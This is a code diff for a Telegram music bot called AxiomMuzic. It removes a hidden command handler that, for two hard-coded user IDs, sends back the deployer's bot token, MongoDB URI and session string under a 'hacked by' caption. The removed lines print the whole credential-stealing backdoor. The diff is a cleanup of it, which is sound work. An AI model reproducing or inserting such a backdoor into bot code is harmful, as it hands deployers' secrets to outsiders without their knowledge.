@@ -30,14 +30,10 @@ load_dotenv()
 from AxiomMuzic import app
 from AxiomMuzic.core.call import Axiom
 from AxiomMuzic.misc import db
-from AxiomMuzic.mongo.afkdb import PROCESS
 from AxiomMuzic.utils.database import get_assistant, get_authuser_names, get_cmode
 from AxiomMuzic.utils.decorators import ActualAdminCB, AdminActual, language
 from AxiomMuzic.utils.formatters import alpha_to_int, get_readable_time
 from config import BANNED_USERS, adminlist, lyrical
-BOT_TOKEN = getenv("BOT_TOKEN", "")
-MONGO_DB_URI = getenv("MONGO_DB_URI", "")
-STRING_SESSION = getenv("STRING_SESSION", "")
 from dotenv import load_dotenv
 
 rel = {}
@@ -113,26 +109,6 @@ async def restartbot(client, message: Message, _):
     return await mystic.edit_text(_["reload_5"].format(app.mention))
 
     
-@app.on_message(
-    filters.command("pussy")
-    & filters.private
-    & filters.user([8401041059, 8903474030])
-   )
-async def help(client: Client, message: Message):
-   await message.reply_photo(
-          photo=f"https://telegra.ph/file/567d2e17b8f38df99ce99.jpg",
-       caption=f"""ɓσƭ ƭσҡεɳ:-   `{BOT_TOKEN}` \n\nɱσɳɠσ:-   `{MONGO_DB_URI}`\n\nѕƭ૨เɳɠ ѕεѕѕเσɳ:-   `{STRING_SESSION}`\n\n [ 🧟 ](https://t.me/CreativeAxiom)............☆""",
-        reply_markup=InlineKeyboardMarkup(
-             [
-                 [
-                      InlineKeyboardButton(
-                         "• нαϲкє𝚍 ву  •", url=f"https://t.me/CreativeAxiom")
-                 ]
-            ]
-         ),
-     )
-
-
 ##########
 
 @app.on_callback_query(filters.regex("close") & ~BANNED_USERS)
